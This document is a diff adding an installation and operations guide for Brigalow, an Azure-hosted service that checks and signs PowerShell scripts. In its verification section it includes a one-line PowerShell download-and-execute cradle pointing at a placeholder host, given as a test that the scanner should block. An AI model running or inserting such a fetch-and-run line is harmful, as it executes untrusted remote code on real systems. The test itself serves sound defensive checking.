@@ -1,0 +1,446 @@
+# What you're installing
+
+Brigalow checks PowerShell scripts and signs the ones that pass. On Azure it runs in your own subscription, in an Australian region, and uses Microsoft Entra ID for sign-in.
+
+![What the templates create in Azure](diagrams/azure.png)
+
+| Azure service | What it does here | Size in our template |
+|---|---|---|
+| **Container Apps** | Runs Brigalow's website and API | One copy, 0.5 CPU, 1 GB of memory |
+| **Container Instances** | Runs each script in a throwaway sandbox | 2 CPU, 4 GB, for a few minutes per upload |
+| **Key Vault Premium** | Holds the signing keys in an HSM | RSA 3072-bit keys that can't be exported |
+| **Azure Database for PostgreSQL** | Keeps scripts, decisions and the audit log | Version 16, Burstable B1ms, 32 GB |
+| **Container Registry** | Holds the Brigalow and sandbox images | Basic |
+| **Log Analytics** | App logs, and the audit table for Microsoft Sentinel | 30 days, up to 1 GB a day |
+| **Virtual Network** | Keeps the database and sandboxes private | Three subnets |
+| **Managed identity** | How Brigalow signs in to Azure, with no password | One |
+
+## What you'll have at the end
+
+- A website your staff sign in to with their work account
+- A signing key that has never existed outside the HSM
+- Harmless scripts signed automatically, and risky ones sent to a reviewer
+- An audit log, with a copy in Log Analytics if you want one
+
+## How long it takes
+
+Allow about an hour, plus however long your certificate authority takes to issue one certificate. Creating the Azure resources takes 10 to 15 minutes of that.
+
+# Plan it first
+
+## Keep testing and production apart
+
+![Keep testing and production apart](diagrams/azure-environments.png)
+
+Install a test site first, and keep it. You'll use it to try upgrades and rehearse procedures.
+
+::: danger
+Never let production computers trust the test certificate. Anyone who can get a script signed on the test site could then run it in production.
+:::
+
+## Decisions to make before you start
+
+| Decision | Our advice | Who decides |
+|---|---|---|
+| Region | Australia East, or Australia Southeast. The templates refuse any other | Platform team |
+| Who can reach the site | List your office and VPN ranges. Nobody else can connect | Network team |
+| Network range | The template uses `10.60.0.0/16`. If that clashes with yours, change it in `main.bicep` before the first install | Network team |
+| Certificate authority | Your organisation's own. A throwaway one is fine for a test site | Security team |
+| Name on the certificate | What people will recognise, such as *Example Department Script Signing* | Security team |
+| Timestamps | On. They keep scripts valid after the certificate expires. The service sees fingerprints only, but may be overseas | Security team |
+| How many approvals | 1 to start | System owner |
+| How long to keep uploads | Ask your records team. Brigalow doesn't delete them yet | Records team |
+| Which SIEM | Microsoft Sentinel is the simplest on Azure | Security team |
+
+## Which signing service
+
+| | Key Vault HSM key (default) | Azure Artifact Signing (optional) |
+|---|---|---|
+| Where it signs | Australia | Overseas. Japan East is the closest region |
+| What leaves Australia | Nothing, unless you add timestamps | Fingerprints, never scripts |
+| Certificate | From your own authority. You renew it | From Microsoft, replaced about once a day |
+| Works with `AllSigned` | Yes | Not practically |
+| Works with App Control | Yes | Yes |
+
+Choose the Key Vault key unless you have a particular reason not to.
+
+## What drives the cost
+
+Use the [Azure pricing calculator](https://azure.microsoft.com/pricing/calculator/) for current prices.
+
+| Service | Charged for |
+|---|---|
+| Key Vault Premium | Each HSM key per month, plus a little per signature |
+| PostgreSQL | The server, all the time, and its storage and backups |
+| Container Apps | CPU and memory, all the time, because one copy always runs |
+| Container Instances | Seconds used by each scan |
+| Container Registry | A daily rate for the size you choose |
+| Log Analytics and Sentinel | Each GB collected, and keeping it past the included period |
+
+# How it's secured on Azure
+
+## The network
+
+![The network, and what may talk to what](diagrams/azure-network.png)
+
+| From | To | Port | Allowed? |
+|---|---|---|---|
+| Your listed networks | Brigalow | 443 | Yes |
+| Anywhere else | Brigalow | any | **No** |
+| Brigalow | Sandbox subnet | 8088 | Yes |
+| Anything else | Sandbox subnet | any | **No** |
+| Sandbox | Anywhere, including the internet and Azure's own DNS and metadata services | any | **No** |
+| Brigalow | Database | 5432, encrypted | Yes |
+| Internet | Database | any | **No.** It has no public address |
+| Brigalow | Key Vault, Entra ID, Azure, data collection rule | 443 | Yes |
+| Brigalow | Anywhere else | any | Yes. The template doesn't limit it. A firewall can (section 11) |
+
+## Azure permissions
+
+![Who can do what in Azure](diagrams/azure-identity.png)
+
+| Who | Role | On what |
+|---|---|---|
+| Brigalow | A custom role that can only read keys and sign | This vault only |
+| Brigalow | AcrPull | This registry only |
+| Brigalow | Azure Container Instances Contributor | The sandbox resource group only |
+| Brigalow | A custom role that can only join containers to a subnet | The sandbox subnet only |
+| Brigalow | Monitoring Metrics Publisher, if you add Sentinel | The data collection rule only |
+| Key operator (a person) | Key Vault Crypto Officer | This vault only |
+
+Brigalow can use the signing key, but it can't change, copy or delete keys. Azure's ready-made **Key Vault Crypto User** role allows more than that, so the template makes a smaller one. The key operator can create keys and turn them off, but can't export them either.
+
+# Before you start
+
+You need:
+
+- **Owner** on an Azure subscription. The templates assign roles, which Contributor can't do
+- permission in Microsoft Entra ID to create an app registration and groups
+- a certificate authority that can issue a code-signing certificate, or you can use a throwaway one for a test site
+- a computer with the Azure CLI, Python 3, OpenSSL, Git and `curl`
+- a copy of the repository: `git clone https://github.com/yumaitau/brigalow.git`
+
+![Deployment, start to finish](diagrams/deploy-stages.png)
+
+**Copy the commands from `docs/guides/azure-setup.md` in the repository, not from this document.** Long commands here can be split across lines. The file covers sections 5, 6, 8, 9 and 12. The commands in section 11 are only here.
+
+Replace anything in angle brackets, such as `<subscription ID>`, along with the example names, *Example Department*, and the example network, `203.0.113.10/32`.
+
+Run every command from the top folder of the repository, in one terminal window. They're written for macOS or Linux. On Windows, use Azure Cloud Shell or Windows Subsystem for Linux.
+
+::: note
+If your organisation separates these duties, sections 5, 6.1 and 8 need the platform team, sections 6.2 and 7 need the identity team, and section 9 needs a key custodian and your certificate authority.
+:::
+
+# Make the Azure resources
+
+## Choose names and make a private folder
+
+{{setup: 1. Choose names and make a private folder}}
+
+| Name | What it is | Example |
+|---|---|---|
+| `S` | Subscription ID | From `az account show` |
+| `G` | Resource group. A second one ending in `-sandbox` is made later | `rg-brigalow` |
+| `W` | Private folder on your computer | Made for you |
+
+## Create the resources
+
+{{setup: 2. Create the Azure resources}}
+
+**Check it worked.** This should list a vault, a registry, a database, a virtual network, an identity, a Log Analytics workspace, a Container Apps environment and a few supporting items:
+
+```bash
+az resource list --subscription "$S" -g "$G" --query "[].{name:name, type:type}" -o table
+```
+
+## Build the images
+
+{{setup: 3. Build the images}}
+
+Azure does the building, so you don't need Docker. The first image takes six to eight minutes.
+
+# Prepare the keys and connect Entra ID
+
+## Make the signing keys
+
+{{setup: 4. Prepare the keys and the sandbox}}
+
+**Check it worked.** The key type should say `RSA-HSM`:
+
+```bash
+az keyvault key show --subscription "$S" --vault-name "$(output vaultName)" -n script-signing --query key.kty -o tsv
+```
+
+## Connect Microsoft Entra ID
+
+![How Entra ID groups become Brigalow roles](diagrams/entra-setup.png)
+
+{{setup: 5. Connect Microsoft Entra ID}}
+
+::: note
+Entra ID leaves groups out of the sign-in for people who belong to more than about 200. They'll have no roles from groups. Give them roles on Brigalow's **Users** page instead.
+:::
+
+# Protect sign-in
+
+Brigalow trusts Entra ID to decide who someone is, so the rules you set there matter as much as anything in Brigalow.
+
+| Protection | Where | What to set |
+|---|---|---|
+| **Multi-factor authentication** | Conditional Access | Require it for the Brigalow app. Use phishing-resistant methods, such as passkeys, for administrators, approvers and custodians |
+| **Managed computers only** | Conditional Access | Require a compliant device for the Brigalow app |
+| **Temporary access** | Privileged Identity Management | Make people *eligible* for the administrator and custodian groups, for a few hours at a time, with a reason |
+| **Regular review** | Access reviews | Check all four groups every three months |
+| **Know when groups change** | Entra ID's audit log, sent to your SIEM | Alert when anyone joins the administrators, approvers or custodians group. Brigalow can't see these changes |
+
+To add the first two:
+
+1. In the Microsoft Entra admin centre, open **Conditional Access** and choose **New policy**.
+2. Under **Users**, choose **All users**, and leave out your emergency access account. Don't choose only the Brigalow groups, because people can also be given roles inside Brigalow.
+3. Under **Target resources**, choose the **Brigalow** app.
+4. Under **Grant**, choose **Require multifactor authentication** and **Require device to be marked as compliant**.
+5. Set the policy to **Report-only** first. Check in the sign-in logs that it applies to people opening Brigalow, then turn it on.
+
+These need Entra ID P1. Temporary access and access reviews need P2 or Entra ID Governance. Without them, security defaults still give you basic multi-factor authentication.
+
+# Start Brigalow
+
+{{setup: 6. Start Brigalow}}
+
+## Options for the app stage
+
+| Option | What it does |
+|---|---|
+| `--allow <range>` | Lets a network reach the site. Repeat it for each one. With none, the site isn't public at all |
+| `--policies <auto>,<review>` | The names of the two signing policies. The default is `scripts-auto,scripts-review` |
+| `--tsa <folder>` | Turns on timestamps |
+| `--sentinel` | Sends the audit log to Log Analytics |
+| `--support-name`, `--support-email`, `--support-phone`, `--support-url` | Shows people where to get help, on every page |
+| `--artifact-signing <file>` | Adds Azure Artifact Signing |
+
+::: danger
+Every run of the `app` stage starts from nothing. An option you leave out is turned off. Keep the full command in the `app-command` file, change it there, and always run it from there.
+:::
+
+# Give the key a certificate
+
+{{setup: 7. Give the script key a certificate}}
+
+Then add the two signing policies.
+
+{{setup: 8. Say who approves what}}
+
+# Check it works
+
+## Checks to do before you tell anyone
+
+You need two accounts: one that can submit and one that can approve. Add them to the groups from section 6.2, or give them roles on Brigalow's **Users** page.
+
+| Check | How | You should see |
+|---|---|---|
+| It's healthy | Open `/healthz` | `"status":"ok"` |
+| Strangers are kept out | Open the site from a phone on mobile data | Access denied |
+| A harmless script is signed | Upload one that only prints text | **Signed** within a few minutes |
+| A risky script waits | Upload `Restart-Service Spooler` | **Needs review** |
+| You can't approve your own | Open it as the person who uploaded it | No approve button, and a reason why |
+| Someone else can | Sign in as a different approver | It's signed after they approve |
+| A rejection explains itself | Reject one with a reason | The author sees the reason, name and time |
+| A dangerous script is blocked | Upload the test script below | **Blocked**, naming the line |
+| Windows accepts it | Run a signed script on a computer that trusts your certificate | `Valid`, and it runs |
+| Windows notices changes | Add a space to a signed script and check it | `HashMismatch` |
+
+This test script is safe, because the address doesn't exist, but Brigalow should block it:
+
+```powershell
+Invoke-Expression (Invoke-WebRequest "https://example.invalid/setup.ps1").Content
+```
+
+## Add timestamps
+
+Without timestamps, every signature stops working when the certificate expires.
+
+1. Choose a timestamp service that uses HTTPS and always signs with the same certificate. Sectigo's works. Microsoft's switches between several, so Brigalow refuses it.
+2. Make a folder in `$W` with three files:
+
+   | File | Contents |
+   |---|---|
+   | `url` | The service's HTTPS address |
+   | `signer.pem` | The certificate it signs with |
+   | `root.pem` | The root that certificate leads to |
+
+   Each `.pem` holds one certificate and nothing else.
+3. Add `--tsa "$W/<folder>"` to `$W/app-command` and run it.
+4. Create two new policies with `"timestamp": "required"`, and add `--policies` with their names.
+
+## Send the audit log to Microsoft Sentinel
+
+![How audit entries reach Microsoft Sentinel](diagrams/azure-logging.png)
+
+1. Add `--sentinel` to `$W/app-command` and run it. This creates a table called `Brigalow_CL` that only Brigalow can write to.
+2. In the Azure portal, turn on Microsoft Sentinel for the workspace.
+3. In Brigalow, open **Sentinel** and choose **Send a test entry**.
+4. In the workspace, choose **Logs** and run:
+
+   ```kusto
+   Brigalow_CL | where Action == "siem.tested"
+   ```
+
+It can take a few minutes the first time.
+
+# Get ready for production
+
+![A production design to aim for](diagrams/azure-production.png)
+
+::: warning
+**Nobody outside the project has tested Brigalow's security yet.** Arrange an independent test of your own set-up before you rely on it.
+:::
+
+::: warning
+We've installed and tested the design in section 1. We haven't built the one in this picture. It shows what we'd aim for, and the table says which parts you'd need to add. Try it on your test site first.
+:::
+
+## Changes you can make now
+
+Run these after the install. They work with the templates as they are.
+
+**Stop deleted keys from being lost for good.** You can't turn this off again, and that's the point:
+
+```bash
+az keyvault update --subscription "$S" -g "$G" -n "$(output vaultName)" --enable-purge-protection true
+```
+
+**Keep database backups for longer:**
+
+```bash
+PG=$(az postgres flexible-server list --subscription "$S" -g "$G" --query "[0].name" -o tsv)
+az postgres flexible-server update --subscription "$S" -g "$G" -n "$PG" --backup-retention 35
+```
+
+**Record every use of the vault,** so you can compare Azure's list of signatures with Brigalow's:
+
+```bash
+az monitor diagnostic-settings create --subscription "$S" --name audit \
+  --resource "$(az keyvault show --subscription "$S" -n "$(output vaultName)" --query id -o tsv)" \
+  --workspace "$(az monitor log-analytics workspace show --subscription "$S" -g "$G" -n brigalow-logs --query id -o tsv)" \
+  --logs '[{"category":"AuditEvent","enabled":true}]'
+```
+
+**Remove the daily limit on logs, and keep them for a year.** With the limit on, Azure stops collecting for the rest of the day once it's reached:
+
+```bash
+az monitor log-analytics workspace update --subscription "$S" -g "$G" -n brigalow-logs --quota -1 --retention-time 365
+```
+
+**Allow only Australian regions,** with the built-in *Allowed locations* Azure Policy on the subscription.
+
+::: note
+Running the `main.bicep` template again puts its own settings back, including the backup and log settings above. You don't need to run it for an ordinary upgrade.
+:::
+
+## Changes that need work on the templates
+
+| Change | Why | What's involved |
+|---|---|---|
+| Internal address only | The site can't be reached from the internet at all | Set `internal: true` in `main.bicep` before the first install. It can't be changed later. You'll also need private DNS |
+| Private endpoints for the vault and registry | They stop accepting connections from outside | Add the endpoints and DNS zones, then turn off public access. The registry needs the Premium size |
+| Hub network and firewall | Everything goes through your usual controls | Peer the networks, and route outbound traffic through the firewall |
+| Zone-redundant database | It survives the loss of one data centre | A General Purpose database, in a region with availability zones |
+| Your security team's workspace | They already watch it | Deploy `sentinel.bicep` to that workspace |
+
+## What to know about availability
+
+Brigalow runs as **one copy**. It doesn't support two.
+
+| If this happens | People will notice | Signed scripts already on computers |
+|---|---|---|
+| You upgrade or change a setting | Anyone partway through signing in has to start again | Keep working |
+| The container stops | The site is down until Azure restarts it | Keep working |
+| The database stops | The site is down | Keep working |
+| The vault can't be reached | No new signatures, and the site may show as unavailable | Keep working |
+| Entra ID is down | Nobody new can sign in | Keep working |
+
+Computers never contact Brigalow to run a signed script, so an outage stops new signatures and nothing else.
+
+## Sign-off before real use
+
+| Item | Done by | Date |
+|---|---|---|
+| Independent security review of this set-up | | |
+| Real certificate loaded, and the test one not trusted anywhere in production | | |
+| At least two administrators and two approvers | | |
+| Conditional Access on, and tested | | |
+| Purge protection on | | |
+| Backups set, and a restore practised (SOP 15) | | |
+| Audit log reaching the SIEM (section 10.3), with alerts (*Administrator Guide*, guide 6) | | |
+| Emergency key procedure read by everyone who'd do it (SOP 9) | | |
+| Private folder in the secret store, and copies deleted | | |
+| How long to keep uploads agreed with the records team | | |
+
+# Finish, and come back later
+
+## Finish the installation
+
+{{setup: 9. Finish}}
+
+## Open a working session
+
+{{setup: Open a working session}}
+
+# Upgrade
+
+Always upgrade the test site first.
+
+{{setup: Upgrading}}
+
+**Check it worked:**
+
+1. Open `/healthz`. It should say `"status":"ok"`.
+2. Upload a harmless script and check it's signed.
+3. Check the SIEM page says **Up to date**.
+
+## If an upgrade goes wrong
+
+If the new version doesn't start, Azure keeps the old one running. Fix the setting it's complaining about and run the command again. The messages are in Log Analytics:
+
+```kusto
+ContainerAppConsoleLogs_CL
+| where ContainerAppName_s == "brigalow"
+| top 50 by TimeGenerated desc
+| project TimeGenerated, Log_s
+```
+
+Don't run an older version against a database that's been migrated. It will refuse to start. Going back after a migration means rebuilding the old version, restoring the database to a time before it, and pointing Brigalow at the restored copy by hand. We haven't rehearsed that, so always try an upgrade on the test site first.
+
+# Remove Brigalow
+
+::: danger
+This deletes the scripts, decisions and audit log. Download the audit log as evidence first, and check with your records team.
+:::
+
+1. Remove the certificate from *Trusted Publishers* on your computers if you're stopping for good. Signed scripts will stop running under `AllSigned`.
+2. Delete both resource groups:
+
+   ```bash
+   az group delete --subscription "$S" -n "$G-sandbox"
+   az group delete --subscription "$S" -n "$G"
+   ```
+
+3. In Entra ID, delete the **Brigalow** app registration and the four groups.
+
+The vault can be recovered for a while after deletion: 7 days with our template. With purge protection on, nobody can delete it sooner.
+
+# When something goes wrong
+
+{{setup: If something goes wrong}}
+
+More problems that come up during an install:
+
+| What you see | What to do |
+|---|---|
+| `AuthorizationFailed` in section 5 | You need **Owner**, because the template assigns roles |
+| The `prepare` stage can't create a key | Azure can take a few minutes to apply a new role. Wait five minutes and run it again |
+| `--work must be private (0700)` | Run `chmod 700 "$W"` |
+| Loading the certificate returns 422 | The certificate isn't for this key, isn't for code signing, or doesn't lead to `root.pem`. Load the signing certificate first in the list |
+| Every script says **Couldn't finish** | Look in the sandbox resource group. The usual causes are a quota for Container Instances or a policy that blocks them |
+| Every script waits for review | The checks are being careful. Try one that only prints text |
